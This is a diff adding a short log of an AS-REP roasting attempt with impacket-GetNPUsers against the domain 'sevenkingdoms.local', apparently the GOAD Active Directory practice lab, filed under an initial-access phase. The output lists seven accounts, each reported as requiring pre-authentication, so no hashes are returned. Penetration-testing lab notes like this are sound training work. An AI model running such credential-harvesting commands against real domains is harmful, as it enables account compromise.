@@ -1,0 +1,14 @@
+# 2026-06-27T05:45:54-10:00
+# phase: 4.2_initial-access
+# tag:   01_asreproast-sevenkingdoms
+# command: impacket-GetNPUsers -dc-ip 192.168.56.10 -no-pass -usersfile /home/kali/Desktop/GOAD-DOC/4.2_initial-access/_wordlists/users_sevenkingdoms.txt sevenkingdoms.local/
+---
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[-] User Administrator doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User joffrey.baratheon doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User robert.baratheon doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User jaime.lannister doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User cersei.lannister doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User tywin.lannister doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User stannis.baratheon doesn't have UF_DONT_REQUIRE_PREAUTH set
